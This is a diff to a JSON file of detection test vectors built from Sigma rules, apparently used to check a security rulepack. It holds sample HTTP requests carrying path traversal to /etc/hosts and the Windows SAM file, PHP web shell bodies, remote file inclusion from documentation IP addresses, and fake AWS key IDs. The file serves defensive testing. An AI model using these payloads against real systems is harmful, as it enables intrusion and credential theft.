@@ -1,5 +1,5 @@
 {
-  "generated_from": "12 Sigma rules",
+  "generated_from": "14 Sigma rules",
   "rulepack_version": 1,
   "vectors": [
     {
@@ -327,7 +327,7 @@
       "python_rules": [
         "Path Traversal Attempt"
       ],
-      "text": "GET /ftp/../../../../etc/hosts HTTP/1.1"
+      "text": "GET /download?f=%2e%2e/%2e%2e/etc/hosts HTTP/1.1"
     },
     {
       "expect_class": "path_traversal",
@@ -342,7 +342,7 @@
       "python_rules": [
         "Path Traversal Attempt"
       ],
-      "text": "GET /view?f=..\\..\\windows\\system32\\config\\sam HTTP/1.1"
+      "text": "GET /ftp/../../../../etc/hosts HTTP/1.1"
     },
     {
       "expect_class": "path_traversal",
@@ -357,7 +357,7 @@
       "python_rules": [
         "Path Traversal Attempt"
       ],
-      "text": "GET /f?p=%2e%2e%2f%2e%2e%2fboot.ini HTTP/1.1"
+      "text": "GET /view?f=..\\..\\windows\\system32\\config\\sam HTTP/1.1"
     },
     {
       "expect_class": "path_traversal",
@@ -372,12 +372,27 @@
       "python_rules": [
         "Path Traversal Attempt"
       ],
-      "text": "GET /read?file=/proc/self/environ HTTP/1.1"
+      "text": "GET /f?p=%2e%2e%2f%2e%2e%2fboot.ini HTTP/1.1"
     },
     {
       "expect_class": "path_traversal",
       "expect_rule": "Path Traversal Attempt",
       "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:4",
+      "owner": "Path Traversal Attempt",
+      "polarity": "positive",
+      "python_classes": [
+        "path_traversal"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Path Traversal Attempt"
+      ],
+      "text": "GET /read?file=/proc/self/environ HTTP/1.1"
+    },
+    {
+      "expect_class": "path_traversal",
+      "expect_rule": "Path Traversal Attempt",
+      "id": "5f1a2b30-0003-4c00-9a01-soc0000000003:positive:5",
       "owner": "Path Traversal Attempt",
       "polarity": "positive",
       "python_classes": [
@@ -526,7 +541,7 @@
       "python_rules": [
         "Credential or Secret Exposure"
       ],
-      "text": "GET /debug?token=AKIAIOSFODNN7EXAMPLE HTTP/1.1"
+      "text": "GET /config?db=jdbc:mysql://db/app HTTP/1.1"
     },
     {
       "expect_class": "credential_access",
@@ -541,27 +556,12 @@
       "python_rules": [
         "Credential or Secret Exposure"
       ],
-      "text": "GET /config?db=jdbc:mysql://db/app HTTP/1.1"
-    },
-    {
-      "expect_class": "credential_access",
-      "expect_rule": "Credential or Secret Exposure",
-      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:5",
-      "owner": "Credential or Secret Exposure",
-      "polarity": "positive",
-      "python_classes": [
-        "credential_access"
-      ],
-      "python_matched": true,
-      "python_rules": [
-        "Credential or Secret Exposure"
-      ],
       "text": "GET /config?c=Data Source=db;password=hunter2 HTTP/1.1"
     },
     {
       "expect_class": "credential_access",
       "expect_rule": "Credential or Secret Exposure",
-      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:6",
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:positive:5",
       "owner": "Credential or Secret Exposure",
       "polarity": "positive",
       "python_classes": [
@@ -627,6 +627,17 @@
       "python_matched": false,
       "python_rules": [],
       "text": "POST /api/session HTTP/1.1 body=email=a@b.c&password=s3cret"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0004-4c00-9a01-soc0000000004:negative:5",
+      "owner": "Credential or Secret Exposure",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /kb/rotating-AKIA-prefixed-access-keys HTTP/1.1"
     },
     {
       "expect_class": "cmd_injection",
@@ -775,7 +786,7 @@
       "python_rules": [
         "Web Shell Upload or Invocation"
       ],
-      "text": "GET /uploads/c99.php?act=ls HTTP/1.1"
+      "text": "POST /upload.php?c=%3C%3Fphp+system%28%24_GET%5B0%5D%29%3F%3E HTTP/1.1"
     },
     {
       "expect_class": "webshell",
@@ -784,15 +795,13 @@
       "owner": "Web Shell Upload or Invocation",
       "polarity": "positive",
       "python_classes": [
-        "cmd_injection",
         "webshell"
       ],
       "python_matched": true,
       "python_rules": [
-        "OS Command Injection Attempt",
         "Web Shell Upload or Invocation"
       ],
-      "text": "POST /upload.php body=<?php system($_GET['c']); ?> HTTP/1.1"
+      "text": "GET /uploads/c99.php?act=ls HTTP/1.1"
     },
     {
       "expect_class": "webshell",
@@ -807,12 +816,27 @@
       "python_rules": [
         "Web Shell Upload or Invocation"
       ],
-      "text": "POST /x.php c=eval($_POST['a']) HTTP/1.1"
+      "text": "POST /upload.php body=<?php system($_GET['c']); ?> HTTP/1.1"
     },
     {
       "expect_class": "webshell",
       "expect_rule": "Web Shell Upload or Invocation",
       "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:3",
+      "owner": "Web Shell Upload or Invocation",
+      "polarity": "positive",
+      "python_classes": [
+        "webshell"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Web Shell Upload or Invocation"
+      ],
+      "text": "POST /x.php c=eval($_POST['a']) HTTP/1.1"
+    },
+    {
+      "expect_class": "webshell",
+      "expect_rule": "Web Shell Upload or Invocation",
+      "id": "5f1a2b30-0006-4c00-9a01-soc0000000006:positive:4",
       "owner": "Web Shell Upload or Invocation",
       "polarity": "positive",
       "python_classes": [
@@ -1002,7 +1026,7 @@
       "python_rules": [
         "Local or Remote File Inclusion"
       ],
-      "text": "GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1"
+      "text": "GET /view?src=php%3A%2F%2Ffilter%2Fconvert.base64-encode HTTP/1.1"
     },
     {
       "expect_class": "file_inclusion",
@@ -1017,7 +1041,7 @@
       "python_rules": [
         "Local or Remote File Inclusion"
       ],
-      "text": "GET /load?f=file:///etc/hosts HTTP/1.1"
+      "text": "GET /index.php?page=php://filter/convert.base64-encode/resource=index HTTP/1.1"
     },
     {
       "expect_class": "file_inclusion",
@@ -1032,7 +1056,7 @@
       "python_rules": [
         "Local or Remote File Inclusion"
       ],
-      "text": "GET /index.php?page=http://198.51.100.5/payload.txt HTTP/1.1"
+      "text": "GET /load?f=file:///etc/hosts HTTP/1.1"
     },
     {
       "expect_class": "file_inclusion",
@@ -1128,12 +1152,27 @@
       "python_rules": [
         "Brute Force Indicator"
       ],
-      "text": "SSH-2.0-libssh-0.9.6"
+      "text": "GET /login HTTP/1.1 User-Agent: Mozilla/5.0+%28Hydra%29"
     },
     {
       "expect_class": "brute_force",
       "expect_rule": "Brute Force Indicator",
       "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:positive:1",
+      "owner": "Brute Force Indicator",
+      "polarity": "positive",
+      "python_classes": [
+        "brute_force"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Brute Force Indicator"
+      ],
+      "text": "SSH-2.0-libssh-0.9.6"
+    },
+    {
+      "expect_class": "brute_force",
+      "expect_rule": "Brute Force Indicator",
+      "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:positive:2",
       "owner": "Brute Force Indicator",
       "polarity": "positive",
       "python_classes": [
@@ -1145,12 +1184,12 @@
         "Automated Scanner User-Agent",
         "Brute Force Indicator"
       ],
-      "text": "GET /login HTTP/1.1 User-Agent: hydra"
+      "text": "GET /login HTTP/1.1 User-Agent: Mozilla/5.0 (Hydra)"
     },
     {
       "expect_class": "brute_force",
       "expect_rule": "Brute Force Indicator",
-      "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:positive:2",
+      "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:positive:3",
       "owner": "Brute Force Indicator",
       "polarity": "positive",
       "python_classes": [
@@ -1207,9 +1246,48 @@
       "text": "POST /api/session HTTP/1.1"
     },
     {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:negative:4",
+      "owner": "Brute Force Indicator",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /hydra/oauth2/auth?client_id=web&response_type=code HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0009-4c00-9a01-soc0000000009:negative:5",
+      "owner": "Brute Force Indicator",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "POST /hydra/oauth2/token HTTP/1.1"
+    },
+    {
       "expect_class": "network_discovery",
       "expect_rule": "Network Service Discovery",
       "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:0",
+      "owner": "Network Service Discovery",
+      "polarity": "positive",
+      "python_classes": [
+        "network_discovery",
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner User-Agent",
+        "Network Service Discovery"
+      ],
+      "text": "GET /robots.txt HTTP/1.1 User-Agent: Nmap%20Scripting%20Engine"
+    },
+    {
+      "expect_class": "network_discovery",
+      "expect_rule": "Network Service Discovery",
+      "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:1",
       "owner": "Network Service Discovery",
       "polarity": "positive",
       "python_classes": [
@@ -1226,7 +1304,7 @@
     {
       "expect_class": "network_discovery",
       "expect_rule": "Network Service Discovery",
-      "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:1",
+      "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:2",
       "owner": "Network Service Discovery",
       "polarity": "positive",
       "python_classes": [
@@ -1241,7 +1319,7 @@
     {
       "expect_class": "network_discovery",
       "expect_rule": "Network Service Discovery",
-      "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:2",
+      "id": "5f1a2b30-0010-4c00-9a01-soc0000000010:positive:3",
       "owner": "Network Service Discovery",
       "polarity": "positive",
       "python_classes": [
@@ -1302,7 +1380,7 @@
         "Automated Scanner Payload Signature",
         "Automated Scanner User-Agent"
       ],
-      "text": "GET / HTTP/1.1 User-Agent: sqlmap/1.7.2#stable"
+      "text": "GET /?id=1 HTTP/1.1 User-Agent%3A+sqlmap%2F1.8.2"
     },
     {
       "expect_class": "scanner",
@@ -1318,12 +1396,28 @@
         "Automated Scanner Payload Signature",
         "Automated Scanner User-Agent"
       ],
-      "text": "GET /admin HTTP/1.1 User-Agent: Nikto/2.5.0"
+      "text": "GET / HTTP/1.1 User-Agent: sqlmap/1.7.2#stable"
     },
     {
       "expect_class": "scanner",
       "expect_rule": "Automated Scanner Payload Signature",
       "id": "5f1a2b30-0011-4c00-9a01-soc0000000011:positive:2",
+      "owner": "Automated Scanner Payload Signature",
+      "polarity": "positive",
+      "python_classes": [
+        "scanner"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Automated Scanner Payload Signature",
+        "Automated Scanner User-Agent"
+      ],
+      "text": "GET /admin HTTP/1.1 User-Agent: Nikto/2.5.0"
+    },
+    {
+      "expect_class": "scanner",
+      "expect_rule": "Automated Scanner Payload Signature",
+      "id": "5f1a2b30-0011-4c00-9a01-soc0000000011:positive:3",
       "owner": "Automated Scanner Payload Signature",
       "polarity": "positive",
       "python_classes": [
@@ -1338,7 +1432,7 @@
     {
       "expect_class": "scanner",
       "expect_rule": "Automated Scanner Payload Signature",
-      "id": "5f1a2b30-0011-4c00-9a01-soc0000000011:positive:3",
+      "id": "5f1a2b30-0011-4c00-9a01-soc0000000011:positive:4",
       "owner": "Automated Scanner Payload Signature",
       "polarity": "positive",
       "python_classes": [
@@ -1462,6 +1556,173 @@
       "python_matched": false,
       "python_rules": [],
       "text": "GET / HTTP/1.1 User-Agent: Googlebot/2.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:0",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "AWS Access Key ID in Request"
+      ],
+      "text": "GET /debug?token=AKIAIOSFODNN7EXAMPLE HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:1",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "AWS Access Key ID in Request"
+      ],
+      "text": "POST /config body=aws_key=AKIA2E0RTYUIOPASDFGH HTTP/1.1"
+    },
+    {
+      "expect_class": "credential_access",
+      "expect_rule": "AWS Access Key ID in Request",
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:positive:2",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "positive",
+      "python_classes": [
+        "credential_access"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "AWS Access Key ID in Request"
+      ],
+      "text": "GET /backup/env?v=AKIAZZ9QWERTY12345XY HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:0",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /kb/rotating-AKIA-prefixed-access-keys HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:1",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /docs/aws/AKIA-key-format HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0013-4c00-9a01-soc0000000013:negative:2",
+      "owner": "AWS Access Key ID in Request",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /index.html HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
+      "expect_rule": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:0",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "positive",
+      "python_classes": [
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Remote File Inclusion by Host Shape"
+      ],
+      "text": "GET /index.php?page=http://198.51.100.5/payload.txt HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
+      "expect_rule": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:1",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "positive",
+      "python_classes": [
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Remote File Inclusion by Host Shape"
+      ],
+      "text": "GET /view?file=https://203.0.113.9/shell.php HTTP/1.1"
+    },
+    {
+      "expect_class": "file_inclusion",
+      "expect_rule": "Remote File Inclusion by Host Shape",
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:positive:2",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "positive",
+      "python_classes": [
+        "file_inclusion"
+      ],
+      "python_matched": true,
+      "python_rules": [
+        "Remote File Inclusion by Host Shape"
+      ],
+      "text": "GET /tpl?template=http://cdn.example.com/evil.phtml HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:0",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /img?path=https://cdn.example.com/photos/a.png&w=400 HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:1",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /preview?target=https://news.example.com/article HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:2",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /unfurl?doc=https://docs.example.com/guide/getting-started HTTP/1.1"
+    },
+    {
+      "expect_class": null,
+      "expect_rule": null,
+      "id": "5f1a2b30-0014-4c00-9a01-soc0000000014:negative:3",
+      "owner": "Remote File Inclusion by Host Shape",
+      "polarity": "negative",
+      "python_classes": [],
+      "python_matched": false,
+      "python_rules": [],
+      "text": "GET /_next/image?url=https%3A%2F%2Fcdn.example.com%2Fhero.jpg&w=1920 HTTP/1.1"
     }
   ]
 }
